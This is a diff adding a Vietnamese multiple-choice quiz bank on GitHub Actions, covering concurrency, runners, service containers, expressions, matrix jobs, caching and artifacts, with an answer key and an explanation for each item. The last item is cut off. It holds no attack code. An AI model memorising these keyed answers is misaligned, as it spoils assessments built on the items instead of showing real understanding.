+      "id": 26,
+      "difficulty": "advanced",
+      "question": "Trong một `concurrency` group đặt `cancel-in-progress: false`, hiện đang có 1 run đang chạy (Run #1) và 1 run đang chờ trong hàng đợi (Run #2). Nếu Run #3 được kích hoạt vào cùng group đó, điều gì xảy ra?",
+      "options": [
+        "Run #3 xếp hàng sau Run #2 (hàng đợi tăng lên 2 pending runs)",
+        "Run #1 bị hủy ngay lập tức để nhường chỗ cho Run #3",
+        "Run #3 bị từ chối và báo lỗi fail",
+        "Run #2 đang chờ (pending) sẽ bị hủy và thay thế bằng Run #3; Run #1 vẫn tiếp tục chạy đến hết"
+      ],
+      "answer": 3,
+      "explanation": "GitHub Actions chỉ duy trì tối đa **1 run đang thực thi** và **1 run đang chờ** cho mỗi concurrency group. Khi Run #3 đến, nó sẽ hủy và thay thế Run #2 đang pending để đảm bảo sau khi Run #1 xong sẽ chạy bản mới nhất.",
+      "category": "Triggers & Concurrency"
+    },
+    {
+      "id": 27,
+      "difficulty": "basic",
+      "question": "Thuộc tính YAML bắt buộc trong mỗi job thông thường (không phải Reusable Workflow) để chỉ định loại máy thực thi là gì?",
+      "options": [
+        "runs-on",
+        "executor",
+        "agent",
+        "machine"
+      ],
+      "answer": 0,
+      "explanation": "`runs-on:` xác định nhãn (label) của GitHub-hosted runner (ví dụ `ubuntu-24.04`, `macos-15`) hoặc danh sách nhãn của Self-hosted runner (`[self-hosted, linux, gpu]`).",
+      "category": "Runners & Services"
+    },
+    {
+      "id": 28,
+      "difficulty": "basic",
+      "question": "Theo chuẩn hiện đại của GitHub Actions (thay thế cú pháp cũ đã bị xóa `::set-output`), cách đúng để xuất output `version=1.2.0` từ một step shell script là gì?",
+      "options": [
+        "`export GITHUB_OUTPUT_version=1.2.0`",
+        "`echo \"version=1.2.0\" >> \"$GITHUB_OUTPUT\"`",
+        "`echo \"::set-output name=version::1.2.0\"`",
+        "`gh output set version 1.2.0`"
+      ],
+      "answer": 1,
+      "explanation": "GitHub đã loại bỏ lệnh stdout `::set-output` vì lý do bảo mật (command injection) và thay bằng việc ghi cặp `key=value` vào file đường dẫn lưu trong biến môi trường `$GITHUB_OUTPUT`.",
+      "category": "Runners & Services"
+    },
+    {
+      "id": 29,
+      "difficulty": "basic",
+      "question": "Để một biến môi trường được tính toán ở Step 1 có thể được đọc ở Step 2 và Step 3 trong CÙNG một job, bạn cần ghi nó vào file nào?",
+      "options": [
+        "`$GITHUB_OUTPUT`",
+        "`$GITHUB_PATH`",
+        "`$GITHUB_ENV`",
+        "`~/.bashrc`"
+      ],
+      "answer": 2,
+      "explanation": "Mỗi step chạy trong một subshell mới nên lệnh `export` thông thường sẽ mất khi kết thúc step. Ghi `KEY=VALUE` vào `$GITHUB_ENV` khiến runner tự động nạp biến đó cho mọi step tiếp theo trong cùng job.",
+      "category": "Runners & Services"
+    },
+    {
+      "id": 30,
+      "difficulty": "basic",
+      "question": "Sau khi tải một binary CLI tùy chỉnh vào thư mục `/opt/mytools/bin` ở Step 1, bạn cần làm gì để các step sau trong cùng job gọi trực tiếp tên lệnh mà không cần gõ đường dẫn đầy đủ?",
+      "options": [
+        "Chạy `export PATH=\"/opt/mytools/bin:$PATH\"` trong Step 1",
+        "Ghi `PATH=/opt/mytools/bin` vào `$GITHUB_OUTPUT`",
+        "Khởi động lại runner bằng `sudo reboot`",
+        "Ghi đường dẫn `/opt/mytools/bin` vào file `$GITHUB_PATH`"
+      ],
+      "answer": 3,
+      "explanation": "Ghi một dòng đường dẫn thư mục vào `$GITHUB_PATH` sẽ tự động prepend thư mục đó vào biến môi trường `PATH` hệ thống cho tất cả các step kế tiếp trong job.",
+      "category": "Runners & Services"
+    },
+    {
+      "id": 31,
+      "difficulty": "intermediate",
+      "question": "Việc ghi nội dung Markdown vào file `$GITHUB_STEP_SUMMARY` trong quá trình chạy job có tác dụng gì?",
+      "options": [
+        "Hiển thị báo cáo Markdown trực quan (bảng biểu, thống kê test, diff) ngay trên trang Job Summary của GitHub Actions UI",
+        "Tự động tạo một comment mới trên Pull Request",
+        "Gửi email tóm tắt cho tất cả thành viên repository",
+        "Ghi đè nội dung file `README.md` của nhánh hiện tại"
+      ],
+      "answer": 0,
+      "explanation": "`$GITHUB_STEP_SUMMARY` là file đặc biệt cho phép từng step xuất nội dung GitHub Flavored Markdown (hỗ trợ cả Mermaid diagram và HTML table) hiển thị trực tiếp trên trang tổng quan Workflow Run.",
+      "category": "Runners & Services"
+    },
+    {
+      "id": 32,
+      "difficulty": "intermediate",
+      "question": "Khối cấu hình `services:` trong một job GitHub Actions được sử dụng cho mục đích nào?",
+      "options": [
+        "Đăng ký dịch vụ systemd trên máy ảo runner",
+        "Khởi chạy các Docker container phụ trợ (như PostgreSQL, Redis, Kafka) chạy song song với job để phục vụ integration testing và tự động dọn dẹp khi job kết thúc",
+        "Deploy ứng dụng trực tiếp lên Kubernetes Services",
+        "Cấu hình microservice routing cho GitHub Pages"
+      ],
+      "answer": 1,
+      "explanation": "Service Containers cho phép khởi chạy nhanh các thành phần phụ thuộc (DB, cache, message broker) song song với vòng đời của job mà không cần cài đặt thủ công trên runner.",
+      "category": "Runners & Services"
+    },
+    {
+      "id": 33,
+      "difficulty": "intermediate",
+      "question": "Khi job chạy trực tiếp trên host VM (`runs-on: ubuntu-24.04`, KHÔNG khai báo `container:`) và định nghĩa service `postgres` với `ports: ['5432:5432']`, mã nguồn test phải kết nối tới PostgreSQL qua hostname nào?",
+      "options": [
+        "`postgres`",
+        "`service.postgres.internal`",
+        "`localhost` (hoặc `127.0.0.1`) cổng `5432`",
+        "`host.docker.internal`"
+      ],
+      "answer": 2,
+      "explanation": "Khi các steps chạy trực tiếp trên runner host (không nằm trong job container), chúng không tham gia chung user-defined Docker bridge network của service container, nên phải truy cập qua cổng đã map lên `localhost`.",
+      "category": "Runners & Services"
+    },
+    {
+      "id": 34,
+      "difficulty": "advanced",
+      "question": "Khi một job khai báo ĐỒNG THỜI cả job `container: node:20` VÀ `services: postgres`, cách kết nối giữa job container và PostgreSQL service khác gì so với chạy trên host VM?",
+      "options": [
+        "Vẫn bắt buộc phải dùng `localhost` và khai báo `ports: ['5432:5432']`",
+        "Không thể dùng đồng thời `container:` và `services:` trong cùng một job",
+        "Phải tra cứu IP động bằng lệnh `docker inspect` trước khi kết nối",
+        "Cả hai container nằm trong cùng Docker network nên job container kết nối trực tiếp bằng hostname `postgres` trên cổng mặc định `5432` mà không cần khai báo `ports:`"
+      ],
+      "answer": 3,
+      "explanation": "GitHub Actions tự tạo một user-defined Docker bridge network cho job khi dùng `container:` cùng `services:`, cung cấp DNS nội bộ cho phép kết nối trực tiếp qua tên service (`postgres:5432`).",
+      "category": "Runners & Services"
+    },
+    {
+      "id": 35,
+      "difficulty": "intermediate",
+      "question": "Tại sao best practice luôn yêu cầu cấu hình `--health-cmd` (ví dụ `pg_isready` hoặc `redis-cli ping`) trong `services.<name>.options`?",
+      "options": [
+        "Để GitHub Actions chờ cho đến khi database/service bên trong container thực sự khởi động xong và sẵn sàng nhận kết nối trước khi bắt đầu chạy các steps của job",
+        "Để tự động restart toàn bộ job nếu ứng dụng test bị crash",
+        "Vì Docker từ chối chạy container nếu thiếu cờ `--health-cmd`",
+        "Để giảm dung lượng RAM tiêu thụ của service container"
+      ],
+      "answer": 0,
+      "explanation": "Container ở trạng thái `running` không đồng nghĩa với PostgreSQL đã khởi tạo xong dữ liệu và mở cổng lắng nghe. `--health-cmd` giúp tránh các lỗi flaky `Connection refused` ở đầu job.",
+      "category": "Runners & Services"
+    },
+    {
+      "id": 36,
+      "difficulty": "basic",
+      "question": "Lý do phổ biến nhất khiến doanh nghiệp triển khai **Self-hosted Runners** thay vì chỉ dùng GitHub-hosted Runners là gì?",
+      "options": [
+        "GitHub-hosted Runners không hỗ trợ chạy Docker",
+        "Cần truy cập tài nguyên trong mạng nội bộ/Private VPC, yêu cầu phần cứng đặc thù (GPU, RAM/CPU lớn) hoặc tối ưu chi phí ở quy mô chạy rất lớn",
+        "GitHub-hosted Runners không hỗ trợ ngôn ngữ Go và Rust",
+        "Self-hosted Runners không cần bảo trì hay cập nhật bảo mật"
+      ],
+      "answer": 1,
+      "explanation": "Self-hosted Runners đặt ngay trong VPC nội bộ giúp truy cập private database/artifactory/K8s cluster mà không cần mở firewall ra internet, đồng thời linh hoạt phần cứng và chi phí.",
+      "category": "Runners & Services"
+    },
+    {
+      "id": 37,
+      "difficulty": "advanced",
+      "question": "Tại sao GitHub khuyến cáo TUYỆT ĐỐI KHÔNG gắn persistent Self-hosted Runner trực tiếp vào một **public repository**?",
+      "options": [
+        "Vì GitHub tính phí cao hơn cho self-hosted runner trên public repo",
+        "Vì self-hosted runner không chạy được trigger `pull_request` trên public repo",
+        "Vì bất kỳ ai cũng có thể fork repo và mở PR chạy mã độc để chiếm quyền máy host, truy cập mạng nội bộ công ty và cài backdoor tồn tại sang các job sau",
+        "Vì public repo bị giới hạn chỉ dùng được 1 runner"
+      ],
+      "answer": 2,
+      "explanation": "Trên public repo, người lạ có thể mở fork PR thực thi mã tùy ý trên runner. Nếu là persistent self-hosted runner, kẻ tấn công có thể pivot vào mạng nội bộ và để lại mã độc đánh cắp secrets của các job kế tiếp.",
+      "category": "Runners & Services"
+    },
+    {
+      "id": 38,
+      "difficulty": "advanced",
+      "question": "**Actions Runner Controller (ARC)** giải quyết bài toán vận hành nào khi triển khai Self-hosted Runners trên Kubernetes?",
+      "options": [
+        "Biên dịch file YAML GitHub Actions thành Kubernetes CronJob",
+        "Thay thế hoàn toàn GitHub API bằng một Git server tự host",
+        "Chuyển đổi Kubernetes Deployment thành Docker Compose",
+        "Tự động scale các ephemeral self-hosted runner Pods theo hàng đợi job thực tế và hủy Pod sạch sẽ ngay sau khi hoàn thành mỗi job"
+      ],
+      "answer": 3,
+      "explanation": "ARC là Kubernetes operator chính thức từ GitHub giúp tự động cấp phát ephemeral runner Pods (scale-from-zero đến hàng trăm Pods) dựa trên số lượng job chờ, đảm bảo tính cô lập sạch cho từng job.",
+      "category": "Runners & Services"
+    },
+    {
+      "id": 39,
+      "difficulty": "intermediate",
+      "question": "Rủi ro vận hành nào có thể xảy ra khi tất cả workflow production đều khai báo `runs-on: ubuntu-latest` thay vì ghim phiên bản cụ thể như `ubuntu-24.04`?",
+      "options": [
+        "Khi GitHub nâng cấp nhãn `ubuntu-latest` sang bản LTS mới (ví dụ 22.04 → 24.04), các gói hệ thống/OpenSSL/Python mặc định thay đổi có thể làm gãy build đột ngột trên toàn bộ repo",
+        "`ubuntu-latest` bị tính phí đắt gấp đôi so với `ubuntu-24.04`",
+        "`ubuntu-latest` không có sẵn Docker CLI và Git",
+        "`ubuntu-latest` không hỗ trợ `actions/cache`"
+      ],
+      "answer": 0,
+      "explanation": "Nhãn `*-latest` là con trỏ động. Khi GitHub chuyển đổi `ubuntu-latest` sang bản OS mới, các thay đổi về thư viện hệ thống (OpenSSL 3, Python version, apt packages) thường gây lỗi bất ngờ nếu bạn không chủ động nâng cấp theo phiên bản ghim cố định.",
+      "category": "Runners & Services"
+    },
+    {
+      "id": 40,
+      "difficulty": "basic",
+      "question": "Cú pháp chuẩn để đánh giá một biểu thức (expression) hoặc truy cập biến context trong file YAML của GitHub Actions là gì?",
+      "options": [
+        "`{{ ... }}`",
+        "`${{ ... }}`",
+        "`$(...)`",
+        "`#{ ... }`"
+      ],
+      "answer": 1,
+      "explanation": "GitHub Actions sử dụng cặp dấu `${{ <expression> }}` để nội suy biến context và gọi các hàm expression như `contains()`, `hashFiles()`, `fromJSON()`.",
+      "category": "Contexts & Matrix"
+    },
+    {
+      "id": 41,
+      "difficulty": "basic",
+      "question": "Thuộc tính context nào trả về đường dẫn Git ref đầy đủ của nhánh hoặc tag đã kích hoạt workflow (ví dụ `refs/heads/main` hoặc `refs/tags/v1.0.0`)?",
+      "options": [
+        "`github.branch`",
+        "`github.commit_ref`",
+        "`github.ref`",
+        "`runner.ref`"
+      ],
+      "answer": 2,
+      "explanation": "`github.ref` chứa full ref (`refs/heads/main`), trong khi `github.ref_name` chứa tên ngắn gọn (`main` hoặc `v1.0.0`).",
+      "category": "Contexts & Matrix"
+    },
+    {
+      "id": 42,
+      "difficulty": "basic",
+      "question": "Sự khác biệt giữa `secrets` context và `vars` context trong GitHub Actions là gì?",
+      "options": [
+        "`secrets` chỉ dùng ở cấp job; `vars` chỉ dùng ở cấp workflow",
+        "`secrets` có thể đọc từ fork PR; `vars` không thể",
+        "`vars` được mã hóa mạnh hơn `secrets`",
+        "`secrets` được mã hóa và tự động che dấu `***` trong log; `vars` là biến cấu hình plain-text không nhạy cảm hiển thị rõ để dễ kiểm tra và debug"
+      ],
+      "answer": 3,
+      "explanation": "Dùng `secrets` cho API keys, tokens, passwords; dùng `vars` (Configuration Variables) cho các giá trị không nhạy cảm như tên region, URL API, tên cluster hoặc feature flags.",
+      "category": "Contexts & Matrix"
+    },
+    {
+      "id": 43,
+      "difficulty": "basic",
+      "question": "Trong `strategy.matrix`, giá trị mặc định của `fail-fast` là gì và hành vi của nó ra sao?",
+      "options": [
+        "`true` — Nếu bất kỳ một matrix job nào thất bại, GitHub sẽ tự động hủy toàn bộ các matrix jobs còn lại đang chạy hoặc đang chờ",
+        "`false` — Tất cả các matrix jobs luôn chạy hết bất kể có job bị lỗi",
+        "`true` — Dừng ngay tại step đầu tiên gặp warning",
+        "`false` — Chỉ hủy khi quá 50% số matrix jobs thất bại"
+      ],
+      "answer": 0,
+      "explanation": "Mặc định `strategy.fail-fast` là `true` để phản hồi nhanh và tiết kiệm runner. Nếu muốn thấy đầy đủ lỗi trên mọi tổ hợp OS/version, hãy đặt `fail-fast: false`.",
+      "category": "Contexts & Matrix"
+    },
+    {
+      "id": 44,
+      "difficulty": "intermediate",
+      "question": "Khi chạy matrix 20 tổ hợp kiểm thử cùng gọi vào một môi trường staging giới hạn tài nguyên, thuộc tính `strategy.max-parallel: 3` có tác dụng gì?",
+      "options": [
+        "Chỉ chọn ngẫu nhiên 3 tổ hợp trong 20 tổ hợp để chạy",
+        "Giới hạn tại một thời điểm chỉ có tối đa 3 matrix jobs được chạy song song; các job còn lại chờ đến lượt",
+        "Tăng số lượng CPU của mỗi runner lên 3 cores",
+        "Thử lại tối đa 3 lần nếu một matrix job bị lỗi"
+      ],
+      "answer": 1,
+      "explanation": "`max-parallel` giới hạn độ song song (concurrency) bên trong một matrix, tránh làm quá tải tài nguyên dùng chung hoặc chạm giới hạn concurrent jobs của tài khoản.",
+      "category": "Contexts & Matrix"
+    },
+    {
+      "id": 45,
+      "difficulty": "intermediate",
+      "question": "Trong `strategy.matrix`, công dụng của hai từ khóa `include` và `exclude` khác nhau như thế nào?",
+      "options": [
+        "`include` chọn file mã nguồn để build; `exclude` bỏ qua file khi checkout",
+        "`include` chỉ định các secret được truyền vào; `exclude` ẩn secret khỏi matrix",
+        "`exclude` loại bỏ những tổ hợp không mong muốn khỏi tích Descartes; `include` bổ sung tổ hợp mới hoặc gán thêm biến phụ cho tổ hợp đã khớp",
+        "`include` chạy trước khi có lỗi; `exclude` chạy sau khi có lỗi"
+      ],
+      "answer": 2,
+      "explanation": "`exclude` cắt bớt các cặp không tương thích (như Windows + bash-only tool), còn `include` giúp thêm tổ hợp ngoại lệ hoặc gắn thêm metadata (như `experimental: true`, `artifact_name`).",
+      "category": "Contexts & Matrix"
+    },
+    {
+      "id": 46,
+      "difficulty": "intermediate",
+      "question": "Một step bên trong job có điều kiện `if: failure()`. Step này sẽ được thực thi khi nào?",
+      "options": [
+        "Chỉ khi toàn bộ các jobs khác trong workflow đều thất bại",
+        "Luôn luôn chạy bất kể kết quả các step trước",
+        "Khi người dùng bấm Cancel workflow",
+        "Khi có bất kỳ step nào trước đó trong cùng job bị thất bại"
+      ],
+      "answer": 3,
+      "explanation": "Ở cấp step, `failure()` trả về `true` nếu có ít nhất một step trước đó trong cùng job thất bại (và không đặt `continue-on-error: true`), rất hữu ích để thu thập log debug hoặc gửi cảnh báo.",
+      "category": "Contexts & Matrix"
+    },
+    {
+      "id": 47,
+      "difficulty": "advanced",
+      "question": "Một step dọn dẹp hoặc thông báo có `if: always()`. Tại sao nhiều kỹ sư SRE thích thay bằng `if: ${{ !cancelled() }}` hoặc `if: ${{ always() && !cancelled() }}` cho bước gửi cảnh báo lỗi?",
+      "options": [
+        "Vì `always()` vẫn chạy kể cả khi workflow bị người dùng hoặc `concurrency` chủ động hủy (cancelled), gây ra các cảnh báo giả (false alerts)",
+        "Vì `always()` không hoạt động trong GitHub Actions nữa",
+        "Vì `always()` chỉ chạy khi tất cả các step trước đều thành công",
+        "Vì `!cancelled()` chạy nhanh hơn `always()` gấp 2 lần"
+      ],
+      "answer": 0,
+      "explanation": "`always()` luôn trả về `true` kể cả khi run bị hủy do `cancel-in-progress: true` hoặc bấm Cancel thủ công. Kiểm tra thêm `!cancelled()` giúp tránh spam cảnh báo giả khi run bị hủy bình thường.",
+      "category": "Contexts & Matrix"
+    },
+    {
+      "id": 48,
+      "difficulty": "intermediate",
+      "question": "Job `build` xuất ra biến output tên `artifact_tag` (đã khai báo ở `jobs.build.outputs`). Biểu thức nào đúng để Job `deploy` (có `needs: build`) đọc được giá trị này?",
+      "options": [
+        "`${{ jobs.build.outputs.artifact_tag }}`",
+        "`${{ needs.build.outputs.artifact_tag }}`",
+        "`${{ steps.build.outputs.artifact_tag }}`",
+        "`${{ github.outputs.build.artifact_tag }}`"
+      ],
+      "answer": 1,
+      "explanation": "Dữ liệu truyền giữa các jobs phụ thuộc nhau được truy cập thông qua `needs` context: `${{ needs.<job_id>.outputs.<output_name> }}`.",
+      "category": "Contexts & Matrix"
+    },
+    {
+      "id": 49,
+      "difficulty": "advanced",
+      "question": "Job `deploy` khai báo `needs: [lint, test-optional]`. Nếu `test-optional` bị **skipped** (do điều kiện `if:` không khớp) còn `lint` thành công, mặc định Job `deploy` sẽ ở trạng thái nào và làm sao để nó vẫn chạy?",
+      "options": [
+        "Mặc định `deploy` vẫn chạy bình thường mà không cần cấu hình thêm",
+        "Mặc định `deploy` báo lỗi fail; phải đặt `continue-on-error: true`",
+        "Mặc định `deploy` cũng bị skipped; cần đặt `if: ${{ always() && needs.lint.result == 'success' && (needs.test-optional.result == 'success' || needs.test-optional.result == 'skipped') }}`",
+        "Mặc định `deploy` bị treo vô hạn ở trạng thái queued"
+      ],
+      "answer": 2,
+      "explanation": "Vì `if:` mặc định ngầm kiểm tra `success()` trên mọi job trong `needs:`, chỉ cần một job tiên quyết bị `skipped` thì job phụ thuộc cũng sẽ bị `skipped` trừ khi kiểm tra tường minh `always()` và `needs.<id>.result`.",
+      "category": "Contexts & Matrix"
+    },
+    {
+      "id": 50,
+      "difficulty": "intermediate",
+      "question": "Đặt `continue-on-error: true` trên một step chạy công cụ kiểm tra bảo mật thử nghiệm sẽ tạo ra hành vi nào nếu step đó trả về exit code khác 0?",
+      "options": [
+        "Step sẽ được tự động chạy lại cho đến khi thành công",
+        "Toàn bộ job sẽ dừng lại ngay nhưng workflow vẫn màu xanh",
+        "Step bị bỏ qua không thực thi ngay từ đầu",
+        "Step vẫn ghi nhận lỗi trong log nhưng không làm thất bại job; các step phía sau tiếp tục chạy bình thường"
+      ],
+      "answer": 3,
+      "explanation": "`continue-on-error: true` cho phép step có thể thất bại mà không làm fail cả job (`steps.<id>.outcome` là `failure` nhưng `steps.<id>.conclusion` là `success`).",
+      "category": "Contexts & Matrix"
+    },
+    {
+      "id": 51,
+      "difficulty": "basic",
+      "question": "Để truy cập giá trị output có tên `image_tag` được xuất ra từ một step có `id: build_step` trong CÙNG một job, biểu thức nào chính xác?",
+      "options": [
+        "`${{ steps.build_step.outputs.image_tag }}`",
+        "`${{ job.steps.build_step.image_tag }}`",
+        "`${{ needs.build_step.outputs.image_tag }}`",
+        "`${{ env.build_step.image_tag }}`"
+      ],
+      "answer": 0,
+      "explanation": "Output của một step trước đó trong cùng job được đọc qua `steps` context theo cú pháp `${{ steps.<step_id>.outputs.<output_name> }}`.",
+      "category": "Contexts & Matrix"
+    },
+    {
+      "id": 52,
+      "difficulty": "advanced",
+      "question": "Làm thế nào để xây dựng **Dynamic Matrix** trong GitHub Actions (danh sách các microservice cần build chỉ được xác định ở runtime dựa trên file thay đổi)?",
+      "options": [
+        "Dùng vòng lặp `for` trực tiếp trong cú pháp YAML của `strategy.matrix`",
+        "Ghi đè file `.github/workflows/ci.yml` trong Step 1 rồi commit lại",
+        "Truyền danh sách ngăn cách bằng dấu phẩy qua `$GITHUB_ENV`",
+        "Sinh chuỗi JSON array (hoặc JSON object) ở Job 1, xuất ra job output, rồi dùng hàm `fromJSON(needs.detect.outputs.matrix)` trong `strategy.matrix` ở Job 2"
+      ],
+      "answer": 3,
+      "explanation": "Hàm `fromJSON()` chuyển chuỗi JSON xuất từ job trước thành mảng/object động để `strategy.matrix` sinh ra đúng số lượng job cần thiết tại runtime.",
+      "category": "Contexts & Matrix"
+    },
+    {
+      "id": 53,
+      "difficulty": "basic",
+      "question": "Action chính thức của GitHub dùng để lưu trữ và khôi phục thư mục dependencies giữa các lần chạy workflow là gì?",
+      "options": [
+        "`actions/cache`",
+        "`actions/store-deps`",
+        "`actions/persist`",
+        "`actions/volume`"
+      ],
+      "answer": 0,
+      "explanation": "`actions/cache` (hiện tại là `@v4`) là action chính thức cho phép lưu và khôi phục thư mục dependencies, build cache giữa các workflow runs.",
+      "category": "Caching & Artifacts"
+    },
+    {
+      "id": 54,
+      "difficulty": "basic",
+      "question": "Hàm expression nào thường được dùng trong `key:` của `actions/cache` để tự động tạo mã băm SHA-256 từ các file lock như `package-lock.json` hoặc `go.sum`?",
+      "options": [
+        "`sha256File('**/package-lock.json')`",
+        "`checksum('**/package-lock.json')`",
+        "`md5('**/package-lock.json')`",
+        "`hashFiles('**/package-lock.json')`"
+      ],
+      "answer": 3,
+      "explanation": "Hàm `hashFiles(path)` tính toán một mã hash duy nhất cho các file khớp pattern. Khi lockfile thay đổi, cache key tự động đổi để tránh dùng cache cũ lỗi thời.",
+      "category": "Caching & Artifacts"
+    },
+    {
+      "id": 55,
+      "difficulty": "intermediate",
+      "question": "Cơ chế hoạt động của `restore-keys` trong `actions/cache` khi exact `key` không khớp (cache miss) là gì?",
+      "options": [
+        "Tìm kiếm theo tiền tố (prefix matching) theo thứ tự từ trên xuống dưới trong danh sách `restore-keys`, và khôi phục bản cache khớp được tạo gần đây nhất",
+        "Tải xuống và gộp toàn bộ mọi bản cache đang có trong repository",
+        "Tự động tạo một branch mới để lưu cache",
+        "Làm thất bại job ngay lập tức vì không có exact match"
+      ],
+      "answer": 0,
+      "explanation": "Khi exact `key` miss, `actions/cache` duyệt lần lượt `restore-keys` theo prefix match để lấy bản cache gần nhất (partial hit), rồi cuối job sẽ lưu bản cache mới ứng với exact `key`.",
+      "category": "Caching & Artifacts"
+    },
+    {
+      "id": 56,
+      "difficulty": "intermediate",
+      "question": "Tính chất **bất biến (immutable)** của cache entry trong GitHub Actions có nghĩa là gì?",
+      "options": [
+        "Cache không bao giờ bị xóa ngay cả khi quá 7 ngày",
+        "Một khi exact `key` đã được tạo và khớp (cache hit), GitHub sẽ không ghi đè lại nội dung vào cùng `key` đó ở cuối job; muốn lưu dữ liệu mới phải dùng một `key` mới",
+        "Không ai có thể xóa cache qua giao diện UI hay REST API",
+        "Chỉ nhánh `main` mới được phép đọc cache"
+      ],
+      "answer": 1,
+      "explanation": "Cache entry được định danh bất biến theo `key`. Nếu job gặp exact cache hit, bước Post-cache sẽ bỏ qua bước lưu vì key đã tồn tại; chỉ khi miss (hoặc partial hit từ `restore-keys`) mới tạo entry mới.",
+      "category": "Caching & Artifacts"
+    },
+    {
+      "id": 57,
+      "difficulty": "intermediate",
+      "question": "Giới hạn dung lượng cache mặc định trên mỗi GitHub repository và chính sách hết hạn khi không truy cập là bao nhiêu?",
+      "options": [
+        "1 GB mỗi repo; xóa sau 24 giờ",
+        "5 GB mỗi repo; xóa sau 30 ngày",
+        "10 GB mỗi repo; xóa cache không được truy cập sau 7 ngày (hoặc đẩy bản cũ nhất theo LRU khi vượt 10 GB)",
+        "Không giới hạn dung lượng; xóa sau 90 ngày"
+      ],
+      "answer": 2,
+      "explanation": "Mỗi repository mặc định có tổng hạn mức cache là 10 GB. Các cache entry không được truy cập trong 7 ngày sẽ bị xóa, và khi tổng dung lượng vượt 10 GB, GitHub sẽ xóa các mục ít dùng nhất.",
+      "category": "Caching & Artifacts"
+    },
+    {
+      "id": 58,
+      "difficulty": "intermediate",
+      "question": "Quy tắc phân lập phạm vi cache theo nhánh (**branch scoping**) của `actions/cache` hoạt động như thế nào?",
+      "options": [
+        "Mọi nhánh trong repository đều đọc và ghi chung một không gian cache không phân tách",
+        "Chỉ có default branch mới được phép tạo cache",
+        "Nhánh `feature-A` có thể đọc cache của nhánh `feature-B` nếu cùng lockfile",
+        "Một nhánh chỉ đọc được cache của chính nó, base branch (đối với PR) và default branch — nhánh `feature-A` KHÔNG thể đọc cache tạo bởi nhánh `feature-B`"
+      ],
+      "answer": 3,
+      "explanation": "Branch scoping ngăn chặn tấn công cache poisoning giữa các nhánh tính năng hoặc fork PR: nhánh con có thể kế thừa cache từ base/default branch nhưng không bao giờ đọc được cache của nhánh anh em.",
+      "category": "Caching & Artifacts"
+    },
+    {
+      "id": 59,
+      "difficulty": "basic",
+      "question": "Sự khác biệt cơ bản về mục đích sử dụng giữa `actions/cache` và `actions/upload-artifact` là gì?",
+      "options": [
+        "`actions/cache` tái sử dụng dependencies giữa nhiều workflow runs để tăng tốc độ; `actions/upload-artifact` lưu trữ kết quả đầu ra (binary, test report) của một workflow run cụ thể để truyền giữa các jobs hoặc tải xuống",
+        "`actions/cache` lưu được tối đa 90 ngày; `actions/upload-artifact` chỉ lưu 7 ngày",
+        "`actions/cache` cho phép tải file `.zip` từ UI; `actions/upload-artifact` không cho tải từ UI",
+        "Hai action này hoàn toàn giống nhau, chỉ khác tên gọi"
+      ],
+      "answer": 0,
+      "explanation": "Cache phục vụ hiệu năng giữa các lần chạy (dependencies, build cache), còn Artifact lưu trữ sản phẩm của từng run (file build, logs, coverage, Playwright video) để truyền sang job sau hoặc kiểm tra.",
+      "category": "Caching & Artifacts"
+    },
+    {
+      "id": 60,
+      "difficulty": "intermediate",
+      "question": "Thời gian lưu trữ (retention) mặc định của Artifact trên GitHub Actions là bao nhiêu ngày và tham số nào dùng để rút ngắn nhằm tiết kiệm chi phí lưu trữ?",
+      "options": [
+        "7 ngày; tùy chỉnh bằng `expire-in:`",
+        "90 ngày; tùy chỉnh bằng `retention-days:` (ví dụ `retention-days: 7`)",
+        "30 ngày; tùy chỉnh bằng `ttl-days:`",
+        "365 ngày; không thể thay đổi trong YAML"
+      ],
+      "answer": 1,
+      "explanation": "Mặc định GitHub giữ artifact trong 90 ngày (tối đa 90 ngày với public repo, có thể đặt tới 400 ngày ở cấp org/repo cho private). Rút ngắn bằng `retention-days: 5` cho build trung gian giúp tiết kiệm storage billing.",
+      "category": "Caching & Artifacts"
+    },
+    {
+      "id": 61,
+      "difficulty": "advanced",
+      "question": "Thay đổi phá vỡ tương thích (breaking change) lớn nhất khi nâng cấp từ `actions/upload-artifact@v3` lên `@v4` đối với các workflow dùng Matrix là gì?",
+      "options": [
+        "v4 không còn hỗ trợ upload thư mục mà chỉ upload được 1 file đơn lẻ",
+        "v4 loại bỏ hoàn toàn tham số `retention-days`",
+        "Artifacts trong v4 là bất biến (immutable) ngay khi tạo — nhiều matrix jobs KHÔNG thể upload ghi nối vào cùng một tên artifact nữa mà phải đặt tên duy nhất (rồi ghép bằng `merge-multiple: true` khi download)",
+        "v4 chỉ hoạt động trên self-hosted runner"
+      ],
+      "answer": 2,
+      "explanation": "Kiến trúc mới của v4 tạo artifact bất biến ngay lập tức (nhanh hơn đến 90%), do đó nếu 2 matrix jobs cùng upload với `name: test-report` sẽ báo lỗi xung đột tên.",
+      "category": "Caching & Artifacts"
+    },
+    {
+      "id": 62,
+      "difficulty": "intermediate",
+      "question": "Trong `docker/build-push-action@v6`, việc cấu hình `cache-from: type=gha` kết hợp `cache-to: type=gha,mode=max` có ý nghĩa gì?",
+      "options": [
+        "Đẩy Docker image thành phẩm lên GitHub Container Registry (`ghcr.io`)",
+        "Chỉ cache layer cuối cùng của Dockerfile trên ổ đĩa máy chủ runner",
+        "Tắt hoàn toàn Docker layer caching để build sạch từ đầu",
+        "Sử dụng GitHub Actions Cache API để lưu và tái sử dụng toàn bộ các lớp build BuildKit, bao gồm cả các intermediate layers trong multi-stage Dockerfile (`mode=max`)"
+      ],
+      "answer": 3,
+      "explanation": "`type=gha` dùng trực tiếp backend GitHub Actions Cache cho Docker Buildx, và `mode=max` export cả các layers trung gian của builder stage (rất cần thiết cho multi-stage builds).",
+      "category": "Caching & Artifacts"
+    },
+    {
+      "id": 63,
+      "difficulty": "advanced",
+      "question": "Khi build nhiều Docker image lớn trong cùng một monorepo với `type=gha,mode=max`, vấn đề gì dễ xảy ra và giải pháp khắc phục là gì?",
+      "options": [
+        "Nhanh chóng chạm giới hạn 10 GB cache của repository gây xóa cache liên tục (cache thrashing); nên tách `scope=<service>` hoặc chuyển sang `type=registry` lưu build cache trên Container Registry",
+        "Docker Buildx sẽ tự động từ chối chạy trên Ubuntu 24.04",
+        "Gây rò rỉ GitHub Secrets vào trong Docker image layers",
+        "Làm giảm tốc độ mạng của GitHub-hosted runner xuống 1 Mbps"
+      ],
+      "answer": 0,
